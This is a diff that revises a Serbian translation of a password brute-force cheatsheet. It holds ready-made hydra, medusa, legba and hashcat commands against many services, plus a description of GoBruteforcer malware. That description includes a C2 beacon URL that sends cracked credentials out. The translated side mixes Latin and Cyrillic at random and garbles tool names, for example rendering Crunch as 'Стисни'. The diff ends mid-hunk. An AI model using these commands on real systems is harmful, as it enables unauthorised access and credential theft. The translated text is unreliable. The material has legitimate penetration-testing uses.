@@ -1,10 +1,10 @@
-# Brute Force - Podsetnik
+# <span class="translation-source-anchor" id="brute-force---cheatsheet"></span>Brute Force – podsetnik
 
 {{#include ../banners/hacktricks-training.md}}
 
-## Podrazumevani podaci za prijavu
+## <span class="translation-source-anchor" id="default-credentials"></span>Podrazumevani podaci za prijavu
 
-**Pretražite Google** za podrazumevane podatke za prijavu za tehnologiju koja se koristi ili **isprobajte ove linkove**:
+**Pretražite Google** da biste pronašli podrazumevane podatke za prijavu za tehnologiju koja se koristi ili **isprobajte ove veze**:
 
 - [**https://github.com/ihebski/DefaultCreds-cheat-sheet**](https://github.com/ihebski/DefaultCreds-cheat-sheet)
 - [**http://www.phenoelit.org/dpl/dpl.html**](http://www.phenoelit.org/dpl/dpl.html)
@@ -19,11 +19,11 @@
 - [**https://many-passwords.github.io/**](https://many-passwords.github.io)
 - [**https://theinfocentric.com/**](https://theinfocentric.com/)
 
-## **Napravite sopstvene rečnike**
+## <span class="translation-source-anchor" id="create-your-own-dictionaries"></span>**Napravite sopstvene rečnike**
 
 Prikupite što više informacija o meti i napravite prilagođeni rečnik. Alati koji mogu pomoći:
 
-### Crunch
+### <span class="translation-source-anchor" id="crunch"></span>Стисни
 
 ```bash
 crunch 4 6 0123456789ABCDEF -o crunch1.txt #From length 4 to 6 using that alphabet
@@ -36,7 +36,7 @@ crunch 4 4 -f /usr/share/crunch/charset.lst mixalpha # Only length 4 using chars
 crunch 6 8 -t ,@@^^%%
 ```
 
-### Liste reči zasnovane na veb-sajtovima
+### <span class="translation-source-anchor" id="website-based-wordlists"></span>Veb-liste reči
 
 ```bash
 # Cewl gets words from the victims page
@@ -51,15 +51,15 @@ cat /path/to/js-urls.txt | python3 getjswords.py
 
 ### [CUPP](https://github.com/Mebus/cupp)
 
-Generišite lozinke na osnovu svog znanja o žrtvi (imena, datumi...)
+Generišite lozinke na osnovu onoga što znate o žrtvi (imena, datumi...)
 
 ```
 python3 cupp.py -h
 ```
 
-### [Wister](https://github.com/cycurity/wister)
+### <span class="translation-source-anchor" id="wister"></span>[Вистер](https://github.com/cycurity/wister)
 
-Alat za generisanje wordlist-a koji vam omogućava da unesete skup reči i kreirate više njihovih varijacija, čime dobijate jedinstven i idealan wordlist za određenu metu.
+Alat za generisanje liste reči koji omogućava da unesete skup reči, a zatim od njih napravite više varijacija i kreirate jedinstvenu, idealnu listu reči za konkretnu metu.
 
 ```bash
 python3 wister.py -w jane doe 2022 summer madrid 1998 -c 1 2 3 4 5 -o wordlist.lst
@@ -80,9 +80,9 @@ Generated 67885 lines.
 Finished in 0.920s.
 ```
 
-### [pydictor](https://github.com/LandGrey/pydictor)
+### <span class="translation-source-anchor" id="pydictor"></span>[пидиктор](https://github.com/LandGrey/pydictor)
 
-### Liste reči
+### <span class="translation-source-anchor" id="wordlists"></span>Liste reči
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -95,19 +95,19 @@ Finished in 0.920s.
 - [**https://hashkiller.io/listmanager**](https://hashkiller.io/listmanager)
 - [**https://github.com/Karanxa/Bug-Bounty-Wordlists**](https://github.com/Karanxa/Bug-Bounty-Wordlists)
 
-## Tok rada internet-wide bruteforcer-a (lekcije iz skenera zasnovanih na Go-u)
+## <span class="translation-source-anchor" id="internet-wide-bruteforcer-workflow-lessons-from-go-based-scanners"></span>Tok rada za napade grubom silom širom interneta (pouke iz skenera zasnovanih na Go-u)
 
-Uočena su sledeća ponašanja u procesu skeniranja GoBruteforcer malware-a; konkretne vrednosti zavise od uzorka.<sup>[[1]](#references)</sup>
+Uočena su sledeća ponašanja u toku skeniranja zlonamernog softvera GoBruteforcer; tačne vrednosti zavise od konkretnog uzorka.<sup>[[1]](#references)</sup>
 
-- Održavajte **skupove radnika prilagođene arhitekturi** (na primer, 95 istovremenih radnika na `x86_64/arm64`, 85 na `i686`, 35 na `armv5tel`, a podrazumevano 50 na drugim arhitekturama), proveravajte broj aktivnih radnika svake sekunde i pokrećite zamenske ako je broj ispod ciljnog; svaki radnik obrađuje najviše jednu ciljnu IP adresu pre izlaska.
-- Generišite **nasumične javne IPv4 adrese**, ali odbacujte očigledno nerutabilne i odabrane opsege koje operateri izbegavaju: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, `/8` opsege sa velikim udelom cloud adresa (`3/15/16/56`) i `/8` opsege povezane sa Ministarstvom odbrane SAD (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
-- **Proverite port servisa** pomoću kratkog vremenskog ograničenja (~2s) pre pokušaja **prijavljivanja u čistom tekstu** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin preko HTTP/80) i koristite **malu ugrađenu listu akreditiva** ako preuzimanje akreditiva sa C2 ne uspe.
-- **Eksfiltrirajte pronađene podatke** pomoću malih HTTP GET beacon zahteva, kao što je `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (kodovi servisa poput `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), uz ponovnu upotrebu uobičajenog pregledačkog User-Agent-a radi uklapanja u saobraćaj.
-- **phpMyAdmin spray** može da isproba oko 80 verovatnih putanja pomoću `GET /index.php?lang=en`, da detektuje PMA oznake (`pmahomme` temu/`phpmyadmin.css`/`navigation.php`) i da analizira `codemirror.css?v=X.Y.Z` kako bi odabrao način autentifikacije: verzije `<4.9` prihvataju GET parametre `pma_username`/`pma_password`; verzije `>=4.9` koriste POST sa `server=1`, CSRF `token` i istim akreditivima.
+- Održavajte **skupove radnika prilagođene arhitekturi** (na primer, 95 istovremenih radnika na `x86_64/arm64`, 85 na `i686`, 35 na `armv5tel` i podrazumevano 50 na drugim arhitekturama), svake sekunde proveravajte aktivne radnike i pokrećite zamene kada ih je manje od ciljnog broja; svaki radnik obrađuje najviše jednu ciljnu IP adresu pre izlaska.
+- Generišite **nasumične javne IPv4 adrese** , ali odbacujte očigledno nedostupne i određene opsege koje operateri izbegavaju: RFC1918, `100.64.0.0/10`, `127.0.0.0/8`, `0.0.0.0/8`, `169.254.0.0/16`, `198.18.0.0/15`, multicast `>=224.0.0.0/4`, opsege `/8` s velikim udelom klaud provajdera (`3/15/16/56`) i opsege `/8` povezane s Ministarstvom odbrane SAD (`6/7/11/21/22/26/28/29/30/33/55/214/215`).
+- **Proverite servisni port** uz kratak vremenski limit (~2 s) pre pokušaja **prijava u čistom tekstu** (FTP/21, MySQL/3306, Postgres/5432, phpMyAdmin preko HTTP/80); ako preuzimanje akreditiva sa C2 ne uspe, upotrebite **malu ugrađenu listu akreditiva** .
+- **Eksfiltrirajte pronađene podatke** pomoću malih HTTP GET signala, kao što je `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` (kodovi servisa, npr. `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), uz ponovnu upotrebu uobičajenog User-Agent stringa pregledača kako biste se uklopili u saobraćaj.
+- **phpMyAdmin napad pokušajima lozinki** može da isproba oko 80 verovatnih putanja pomoću `GET /index.php?lang=en`, otkrije PMA oznake (tema `pmahomme`/`phpmyadmin.css`/`navigation.php`) i raščlani `codemirror.css?v=X.Y.Z` da bi odredio način autentifikacije: verzije `<4.9` prihvataju GET parametre `pma_username`/`pma_password`; verzije `>=4.9` koriste POST sa `server=1`, CSRF `token` i istim akreditivima.
 
-## Servisi
+## <span class="translation-source-anchor" id="services"></span>Servisi
 
-Poređani abecedno po nazivu servisa.
+Poređano abecednim redom po nazivu servisa.
 
 ### AFP
 
@@ -127,7 +127,7 @@ msf> run
 nmap --script ajp-brute -p 8009 <IP>
 ```
 
-### AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM i Solace)
+### <span class="translation-source-anchor" id="amqp-activemq-rabbitmq-qpid-joram-and-solace"></span>AMQP (ActiveMQ, RabbitMQ, Qpid, JORAM и Solace)
 
 ```bash
 legba amqp --target localhost:5672 --username admin --password data/passwords.txt [--amql-ssl]
@@ -177,11 +177,11 @@ medusa -u root -P 500-worst-passwords.txt -h <IP> -M ftp
 legba ftp --username admin --password wordlists/passwords.txt --target localhost:21
 ```
 
-### HTTP generički brute
+### <span class="translation-source-anchor" id="http-generic-brute"></span>Generički HTTP napad grubom silom
 
 #### [**WFuzz**](../pentesting-web/web-tool-wfuzz.md)
 
-### HTTP Basic Auth
+### <span class="translation-source-anchor" id="http-basic-auth"></span>HTTP osnovna autentifikacija
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst sizzle.htb.local http-get /certsrv/
@@ -197,16 +197,16 @@ legba http.ntlm1 --domain example.org --workstation client --username admin --pa
 legba http.ntlm2 --domain example.org --workstation client --username admin --password wordlists/passwords.txt --target https://localhost:8888/
 ```
 
-### HTTP - POST obrazac
+### <span class="translation-source-anchor" id="http---post-form"></span>HTTP – obrazac za POST zahtev
 
 ```bash
 hydra -L /usr/share/brutex/wordlists/simple-users.txt -P /usr/share/brutex/wordlists/password.lst domain.htb  http-post-form "/path/index.php:name=^USER^&password=^PASS^&enter=Sign+in:Login name or password is incorrect" -V
 # Use https-post-form mode for https
 ```
 
-Za http**s** morate da promenite „http-post-form“ u „**https-post-form“
+За http**s** морате да промените "http-post-form" у "**https-post-form"**
 
-### **HTTP - CMS --** (W)ordpress, (J)oomla or (D)rupal or (M)oodle
+### <span class="translation-source-anchor" id="http---cms----wordpress-joomla-or-drupal-or-moodle"></span>**HTTP - CMS --** (W)ordpress, (J)oomla или (D)rupal или (M)oodle
 
 ```bash
 cmsmap -f W/J/D/M -u a -p a https://wordpress.com
@@ -345,13 +345,13 @@ nmap --script oracle-brute -p 1521 --script-args oracle-brute.sid=<SID> <IP>
 legba oracle --target localhost:1521 --oracle-database SYSTEM --username admin --password data/passwords.txt
 ```
 
-Da biste koristili **oracle_login** sa **patator**, potrebno je da **instalirate**:
+Да бисте користили **oracle_login** са алатком **patator** , потребно је да је **инсталирате**:
 
 ```bash
 pip3 install cx_Oracle --upgrade
 ```
 
-[Offline OracleSQL hash bruteforce](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**versions 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** and **11.2.0.3**):
+[Офлајн груба сила над OracleSQL хешом](https://github.com/carlospolop/hacktricks/blob/master/network-services-pentesting/1521-1522-1529-pentesting-oracle-listener/remote-stealth-pass-brute-force.md#outer-perimeter-remote-stealth-pass-brute-force) (**верзије 11.1.0.6, 11.1.0.7, 11.2.0.1, 11.2.0.2,** и **11.2.0.3**):
 
 ```bash
  nmap -p1521 --script oracle-brute-stealth --script-args oracle-brute-stealth.sid=DB11g -n 10.11.21.30
@@ -384,7 +384,7 @@ legba pgsql --username admin --password wordlists/passwords.txt --target localho
 
 ### PPTP
 
-Možete preuzeti `.deb` paket za instalaciju sa [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
+Пакет `.deb` за инсталацију можете преузети са [https://http.kali.org/pool/main/t/thc-pptp-bruter/](https://http.kali.org/pool/main/t/thc-pptp-bruter/)
 
 ```bash
 sudo dpkg -i thc-pptp-bruter*.deb #Install the package
@@ -410,7 +410,7 @@ legba redis --target localhost:6379 --username admin --password data/passwords.t
 
 ### Rexec
 
-Za ponašanje Rexec servisa koji koristi autentifikaciju lozinkom pogledajte [Pentesting Rexec (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
+Понашање услуге Rexec при аутентификацији лозинком описано је у одељку [Тестирање Rexec-а (512/TCP)](../network-services-pentesting/512-pentesting-rexec.md).
 
 ```bash
 hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
@@ -418,7 +418,7 @@ hydra -l <username> -P <password_file> rexec://<Victim-IP> -v -V
 
 ### Rlogin
 
-Za autentifikaciju trusted-host i pristup terminalu pogledajte [Pentesting Rlogin (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
+Аутентификација помоћу поузданих хостова и приступ терминалу описани су у одељку [Тестирање Rlogin-а (513/TCP)](../network-services-pentesting/pentesting-rlogin.md#rlogin-513tcp).
 
 ```bash
 hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
@@ -426,7 +426,7 @@ hydra -l <username> -P <password_file> rlogin://<Victim-IP> -v -V
 
 ### Rsh
 
-Za autentifikaciju putem pouzdanih hostova i udaljeno izvršavanje komandi pogledajte [Pentesting Rsh (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
+Аутентификација помоћу поузданих хостова и удаљене команде описани су у одељку [Тестирање Rsh-а (514/TCP)](../network-services-pentesting/pentesting-rlogin.md#rsh-514tcp).
 
 ```bash
 hydra -L <Username_list> rsh://<Victim_IP> -v -V
@@ -517,13 +517,13 @@ legba ssh --username admin --password wordlists/passwords.txt --target localhost
 legba ssh --username admin --password '@/some/path/*' --ssh-auth-mode key --target localhost:22
 ```
 
-#### Slabi SSH ključevi / predvidljivi PRNG u Debianu
+#### <span class="translation-source-anchor" id="weak-ssh-keys--debian-predictable-prng"></span>Слаби SSH кључеви / предвидљиви PRNG у Debian-у
 
-Neki sistemi imaju poznate nedostatke u slučajnom semenu koje se koristi za generisanje kriptografskog materijala. To može dovesti do dramatično smanjenog prostora ključeva, koji se može brute-force-ovati alatima kao što je [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Dostupni su i unapred generisani skupovi slabih ključeva, kao što je [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
+Неки системи имају познате недостатке у насумичном почетном стању које се користи за генерисање криптографског материјала. То може довести до драстично смањеног простора кључева, који се може претражити грубом силом помоћу алата као што је [snowdroppe/ssh-keybrute](https://github.com/snowdroppe/ssh-keybrute). Доступни су и унапред генерисани скупови слабих кључева, као што је [g0tmi1k/debian-ssh](https://github.com/g0tmi1k/debian-ssh).
 
-### STOMP (ActiveMQ, RabbitMQ, HornetQ i OpenMQ)
+### <span class="translation-source-anchor" id="stomp-activemq-rabbitmq-hornetq-and-openmq"></span>STOMP (ActiveMQ, RabbitMQ, HornetQ и OpenMQ)
 
-Tekstualni protokol STOMP je široko korišćen protokol za razmenu poruka koji **omogućava nesmetanu komunikaciju i interakciju sa popularnim servisima za redove poruka**, kao što su RabbitMQ, ActiveMQ, HornetQ i OpenMQ. Pruža standardizovan i efikasan način za razmenu poruka i obavljanje različitih operacija razmene poruka.
+Текстуални протокол STOMP је широко коришћен протокол за размену порука који **омогућава беспрекорну комуникацију и интеракцију са популарним сервисима за редове порука** , као што су RabbitMQ, ActiveMQ, HornetQ и OpenMQ. Омогућава стандардизован и ефикасан начин размене порука и обављања различитих операција размене порука.
 
 ```bash
 legba stomp --target localhost:61613 --username admin --password data/passwords.txt
@@ -563,30 +563,30 @@ set RHOSTS <ip>
 set PASS_FILE /usr/share/metasploit-framework/data/wordlists/passwords.lst
 ```
 
-### Winrm
+### WinRM
 
 ```bash
 crackmapexec winrm <IP> -d <Domain Name> -u usernames.txt -p passwords.txt
 ```
 
 
-## Lokalno
+## <span class="translation-source-anchor" id="local"></span>Локално
 
-### Online cracking baze podataka
+### <span class="translation-source-anchor" id="online-cracking-databases"></span>Онлајн базе података за разбијање лозинки
 
-- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 i SHA1)
-- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 sa ili bez ESS/SSP i sa vrednošću bilo kog challenge-a)
-- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (Hash-evi, WPA2 capture-i i arhive MSOffice, ZIP, PDF...)
-- [https://crackstation.net/](https://crackstation.net) (Hash-evi)
+- [~~http://hashtoolkit.com/reverse-hash?~~](http://hashtoolkit.com/reverse-hash?) (MD5 и SHA1)
+- [https://shuck.sh/get-shucking.php](https://shuck.sh/get-shucking.php) (MSCHAPv2/PPTP-VPN/NetNTLMv1 са или без ESS/SSP-а и са било којом вредношћу изазова)
+- [https://www.onlinehashcrack.com/](https://www.onlinehashcrack.com) (хешеви, WPA2 снимци и архиве MSOffice, ZIP, PDF...)
+- [https://crackstation.net/](https://crackstation.net) (хешеви)
 - [https://md5decrypt.net/](https://md5decrypt.net) (MD5)
-- [https://gpuhash.me/](https://gpuhash.me) (Hash-evi i hash-evi fajlova)
-- [https://hashes.org/search.php](https://hashes.org/search.php) (Hash-evi)
-- [https://www.cmd5.org/](https://www.cmd5.org) (Hash-evi)
+- [https://gpuhash.me/](https://gpuhash.me) (хешеви и хешеви датотека)
+- [https://hashes.org/search.php](https://hashes.org/search.php) (хешеви)
+- [https://www.cmd5.org/](https://www.cmd5.org) (хешеви)
 - [https://hashkiller.co.uk/Cracker](https://hashkiller.co.uk/Cracker) (MD5, NTLM, SHA1, MySQL5, SHA256, SHA512)
 - [https://www.md5online.org/md5-decrypt.html](https://www.md5online.org/md5-decrypt.html) (MD5)
 - [http://reverse-hash-lookup.online-domain-tools.com/](http://reverse-hash-lookup.online-domain-tools.com)
 
-Pogledajte ovo pre nego što pokušate da brute force-ujete hash.
+Погледајте ово пре него што покушате да грубом силом откријете хеш.
 
 ### ZIP
 
@@ -606,9 +606,9 @@ hashcat.exe -m 13600 -a 0 .\hashzip.txt .\wordlists\rockyou.txt
 .\hashcat.exe -m 13600 -i -a 0 .\hashzip.txt #Incremental attack
 ```
 
-#### Known plaintext zip attack
+#### <span class="translation-source-anchor" id="known-plaintext-zip-attack"></span>Напад на ZIP са познатим отвореним текстом
 
-Koristite [`bkcrack`](https://github.com/kimci86/bkcrack) protiv unosa **ZipCrypto** kada znate najmanje 12 bajtova toka pre šifrovanja, uključujući 8 uzastopnih bajtova. Kod unosa koji su sačuvani bez kompresije, originalni bajtovi datoteke dostupni su kao taj tok. Za DEFLATE unos, samo poznavanje originalne datoteke nije dovoljno: napad zahteva odgovarajuće komprimovane bajtove, koji zavise od kompresora i podešavanja. `bkcrack` vraća interne ključeve; vraćanje originalne lozinke nije obavezno.<sup>[[16]](#references)[[17]](#references)</sup> Pogledajte [ZIP tricks](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) za strukturnu trijažu ZIP datoteka.
+Користите [`bkcrack`](https://github.com/kimci86/bkcrack) против уноса **ZipCrypto** када знате најмање 12 бајтова тока пре шифровања, укључујући 8 узастопних бајтова. Код уноса који се чувају без компресије, оригинални бајтови датотеке доступни су као тај ток. За DEFLATE унос, познавање само оригиналне датотеке није довољно: нападу су потребни одговарајући компресовани бајтови, који зависе од компресора и његових подешавања. `bkcrack` открива интерне кључеве; опоравак оригиналне лозинке није неопходан.<sup>[[16]](#references)[[17]](#references)</sup> Погледајте [ZIP трикове](../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/zips-tricks.md) за структурну анализу ZIP датотека.
 
 ```bash
 bkcrack -L encrypted.zip  # identify ZipCrypto and Store/Deflate entries
@@ -644,9 +644,9 @@ sudo apt-get install qpdf
 qpdf --password=<PASSWORD> --decrypt encrypted.pdf plaintext.pdf
 ```
 
-### PDF Owner lozinka
+### <span class="translation-source-anchor" id="pdf-owner-password"></span>Власничка лозинка за PDF
 
-Da biste crackovali PDF Owner lozinku, pogledajte ovo: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
+Да бисте разбили власничку лозинку за PDF, погледајте ово: [https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/](https://blog.didierstevens.com/2022/06/27/quickpost-cracking-pdf-owner-passwords/)
 
 ### JWT
 
@@ -662,7 +662,7 @@ python jwt2john.py eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJkYXRhIjoie1widXNlcm5h
 john jwt.john #It does not work with Kali-John
 ```
 
-### NTLM cracking
+### <span class="translation-source-anchor" id="ntlm-cracking"></span>Разбијање NTLM-а
 
 ```bash
 Format:USUARIO:ID:HASH_LM:HASH_NT:::
@@ -670,7 +670,7 @@ john --wordlist=/usr/share/wordlists/rockyou.txt --format=NT file_NTLM.hashes
 hashcat -a 0 -m 1000 --username file_NTLM.hashes /usr/share/wordlists/rockyou.txt --potfile-path salida_NT.pot
 ```
 
-### Keepass
+### KeePass
 
 ```bash
 sudo apt-get install -y kpcli #Install keepass tools like keepass2john
@@ -688,11 +688,11 @@ hashcat -m 13100 --force -a 0 hashes.kerberoast passwords_kerb.txt
 ./tgsrepcrack.py wordlist.txt 1-MSSQLSvc~sql01.medin.local~1433-MYDOMAIN.LOCAL.kirbi
 ```
 
-### LUKS image
+### <span class="translation-source-anchor" id="lucks-image"></span>LUKS слика
 
-#### Metod 1
+#### <span class="translation-source-anchor" id="method-1"></span>Метод 1
 
-Instalirajte: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
+Инсталација: [https://github.com/glv2/bruteforce-luks](https://github.com/glv2/bruteforce-luks)
 
 ```bash
 bruteforce-luks -f ./list.txt ./backup.img
@@ -701,7 +701,7 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-#### Metod 2
+#### <span class="translation-source-anchor" id="method-2"></span>Метод 2
 
 ```bash
 cryptsetup luksDump backup.img #Check that the payload offset is set to 4096
@@ -712,9 +712,9 @@ ls /dev/mapper/ #You should find here the image mylucksopen
 mount /dev/mapper/mylucksopen /mnt
 ```
 
-Još jedan Luks BF vodič: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
+Још један водич за грубо пробијање LUKS-а: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1](http://blog.dclabs.com.br/2020/03/bruteforcing-linux-disk-encription-luks.html?m=1)
 
-### Mysql
+### MySQL
 
 ```bash
 #John hash format
@@ -722,7 +722,7 @@ Još jedan Luks BF vodič: [http://blog.dclabs.com.br/2020/03/bruteforcing-linux
 dbuser:$mysqlna$112233445566778899aabbccddeeff1122334455*73def07da6fba5dcc1b19c918dbd998e0d1f3f9d
 ```
 
-### PGP/GPG приватни ključ
+### <span class="translation-source-anchor" id="pgpgpg-private-key"></span>Приватни PGP/GPG кључ
 
 ```bash
 gpg2john private_pgp.key #This will generate the hash and save it in a file
@@ -733,16 +733,16 @@ john --wordlist=/usr/share/wordlists/rockyou.txt ./hash
 
 <figure><img src="../images/image (663).png" alt=""><figcaption></figcaption></figure>
 
-### DPAPI Master Key
+### <span class="translation-source-anchor" id="dpapi-master-key"></span>DPAPI glavni ključ
 
 Koristite [https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py](https://github.com/openwall/john/blob/bleeding-jumbo/run/DPAPImk2john.py), a zatim john
 
-### Open Office kolona zaštićena lozinkom
+### <span class="translation-source-anchor" id="open-office-pwd-protected-column"></span>Zaštićena kolona u Open Office dokumentu
 
-Ako imate xlsx datoteku sa kolonom zaštićenom lozinkom, možete je otključati:
+Ako imate xlsx datoteku sa kolonom zaštićenom lozinkom, možete ukloniti zaštitu:
 
-- **Otpremite je na Google Drive** i lozinka će biti automatski uklonjena
-- Da biste je **ručno uklonili**:
+- **Otpremite je na Google disk** i lozinka će biti automatski uklonjena
+- Da biste je **uklonili** **ručno**:
 
 ```bash
 unzip file.xlsx
@@ -753,7 +753,7 @@ hashValue="hFq32ZstMEekuneGzHEfxeBZh3hnmO9nvv8qVHV8Ux+t+39/22E3pfr8aSuXISfrRV9UV
 zip -r file.xls .
 ```
 
-### PFX sertifikati
+### <span class="translation-source-anchor" id="pfx-certificates"></span>PFX sertifikati
 
 ```bash
 # From https://github.com/Ridter/p12tool
@@ -762,33 +762,33 @@ zip -r file.xls .
 crackpkcs12 -d /usr/share/wordlists/rockyou.txt ./cert.pfx
 ```
 
-## Alati
+## <span class="translation-source-anchor" id="tools"></span>Alati
 
-**Primeri hash vrednosti:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
+**Primeri heševa:** [https://openwall.info/wiki/john/sample-hashes](https://openwall.info/wiki/john/sample-hashes)
 
-### Hash-identifier
+### <span class="translation-source-anchor" id="hash-identifier"></span>Identifikator heša
 
 ```bash
 hash-identifier
 > <HASH>
 ```
 
-### Liste reči
+### <span class="translation-source-anchor" id="wordlists-1"></span>Rečnici
 
 - **Rockyou**
-- [**Probable-Wordlists**](https://github.com/berzerk0/Probable-Wordlists)
+- [**Verovatni rečnici**](https://github.com/berzerk0/Probable-Wordlists)
 - [**Kaonashi**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/wordlists)
-- [**Seclists - Passwords**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
+- [**Seclists - lozinke**](https://github.com/danielmiessler/SecLists/tree/master/Passwords)
 
-### **Alati za generisanje wordlista**
+### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**Alati za generisanje rečnika**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Napredni generator keyboard-walk obrazaca sa podesivim osnovnim znakovima, mapom tastature i putanjama.
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** Napredni generator nizova pritisaka tastera sa podesivim osnovnim znakovima, rasporedom tastature i putanjama.
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
 ```
 
-### John mutation
+### <span class="translation-source-anchor" id="john-mutation"></span>Johnova mutacija
 
 Pročitajte _**/etc/john/john.conf**_ i podesite ga
 
@@ -799,21 +799,21 @@ john --wordlist=words.txt --rules=all --stdout > w_mutated.txt #Apply all rules
 
 ### Hashcat
 
-#### Hashcat attacks
+#### <span class="translation-source-anchor" id="hashcat-attacks"></span>Hashcat napadi
 
-- **Wordlist attack** (`-a 0`) sa pravilima
+- **Napad rečnikom** (`-a 0`) sa pravilima
 
-**Hashcat** već dolazi sa **fasciklom koja sadrži pravila**, ali [**ovde možete pronaći druga zanimljiva pravila**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
+**Hashcat** već sadrži **fasciklu sa pravilima** , ali možete pronaći [**još zanimljivih pravila ovde**](https://github.com/kaonashi-passwords/Kaonashi/tree/master/rules).
 
 ```
 hashcat.exe -a 0 -m 1000 C:\Temp\ntlm.txt .\rockyou.txt -r rules\best64.rule
 ```
 
-#### Objasnite i analizirajte rule fajlove
+#### <span class="translation-source-anchor" id="explain-and-profile-rule-files"></span>Objašnjenje i profilisanje datoteka pravila
 
-Hashcat rules izvršavaju opcodes sleva nadesno. Ovo je lako pogrešno protumačiti kada operacije deluju na poziciji nula: `^e ^h ^t` prvo dodaje `e`, zatim `h`, pa `t` na početak, čime se `password` menja u `thepassword`. Zamene upoređuju bajtove i razlikuju velika i mala slova, pa pravilo kao što je `sa@` ne menja ništa kada je `A` veliko slovo. Testirajte nepoznata pravila na reprezentativnim osnovnim rečima sa malim, velikim i kombinovanim slovima pre nego što potrošite GPU vreme na njih.<sup>[[6]](#references)[[9]](#references)</sup>
+Hashcat pravila izvršavaju operacijske kodove sleva nadesno. To se lako pogrešno pročita kada operacije deluju na poziciji nula: `^e ^h ^t` dodaje prefiks `e`, zatim `h`, pa `t`, čime se `password` menja u `thepassword`. Zamene porede bajtove uz razlikovanje velikih i malih slova, pa pravilo poput `sa@` ne menja ništa kada je `A` veliko slovo. Testirajte nepoznata pravila na reprezentativnim osnovnim rečima koje sadrže mala, velika i kombinovana slova pre nego što na njih potrošite vreme GPU-a.<sup>[[6]](#references)[[9]](#references)</sup>
 
-[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) može da prikaže svakog kandidata tokom obrade i da sumira raspodelu opcodes u celom rule fajlu. Statički broj opcodes otkriva da li fajl uglavnom dodaje znakove na kraj ili početak, zamenjuje ih ili ih skraćuje. Oni ne dokazuju da će pravilo probiti lozinku, ali pomažu u izboru rule seta koji odgovara uočenim obrascima lozinki ciljne populacije.<sup>[[6]](#references)[[9]](#references)</sup>
+[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) može da prikaže svakog međukandidata i da sažme raspodelu operacijskih kodova u celoj datoteci pravila. Statistički broj operacijskih kodova otkriva da li datoteka uglavnom dodaje znakove na kraj ili početak, zamenjuje ih ili ih skraćuje. Oni ne dokazuju da će pravilo otkriti lozinku, ali pomažu pri izboru skupa pravila koji odgovara uočenim obrascima lozinki ciljne populacije.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### Smanjite broj suvišnih pravila pomoću debug logova
+#### <span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Smanjite broj redundantnih pravila pomoću evidencije za otklanjanje grešaka
 
